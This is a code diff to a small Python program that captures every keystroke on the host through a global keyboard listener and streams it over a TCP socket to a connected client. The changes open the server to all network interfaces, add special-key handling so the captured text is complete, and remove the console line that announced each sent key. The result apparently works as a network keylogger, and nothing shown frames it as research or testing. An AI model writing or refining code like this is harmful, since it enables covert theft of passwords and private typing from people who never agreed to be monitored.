@@ -6,7 +6,7 @@ import threading
 def create_server():
     print("Starting server...")
     server = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-    server.bind(("127.0.0.1", 8080))
+    server.bind(("0.0.0.0", 8080))
     server.listen(5)
     print("Server listening")
     return server
@@ -19,8 +19,12 @@ def accept_connections(server):
 
 def key_thread(client_socket):
     def send_key(key):
-        client_socket.send(key.char.encode())
-        print(f"Sent key: {key}")
+        SPECIAL = {Key.backspace: "\b", Key.enter: "\n", Key.space: " ", Key.tab: "\t"}
+        if key in SPECIAL:
+            client_socket.send(SPECIAL[key].encode())
+        elif getattr(key, "char", None):
+            client_socket.send(key.char.encode())
+
     with Listener(on_press=send_key) as key_listener:
         key_listener.join()
 
